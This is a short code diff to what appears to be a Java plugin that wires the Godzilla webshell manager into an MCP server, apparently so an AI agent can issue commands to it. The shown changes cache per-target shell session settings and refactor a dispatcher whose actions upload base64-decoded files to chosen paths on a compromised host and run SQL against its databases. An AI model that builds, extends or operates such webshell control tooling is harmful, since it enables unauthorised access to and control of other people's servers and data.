@@ -2590,6 +2936,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
 
             log("[MCP] ====== Payload 就绪 ======");
             payloadCache.put(url, p);
+            sessionConfigs.put(url, copyShellConfig(entity));
             return p;
         }
 
@@ -2611,12 +2958,7 @@ public class GodzillaMcpServerPlugin implements Plugin {
                     byte[] uploadData = Base64.getDecoder().decode(requireParam(params, "base64Data"));
                     return payload.uploadFile(requireParam(params, "filePath"), uploadData) ? "Success" : "Failed";
                 case "execSql":
-                    return payload.execSql(
-                            requireParam(params, "dbType"), requireParam(params, "dbHost"),
-                            params.get("dbPort").getAsInt(), requireParam(params, "dbUser"),
-                            requireParam(params, "dbPass"), requireParam(params, "dbName"),
-                            params.get("execType").getAsJsonObject().asMap(), requireParam(params, "execSql")
-                    );
+                    return executeSqlWithPayload(payload, params);
                 default:
                     throw new Exception("Unknown action: " + action);
             }
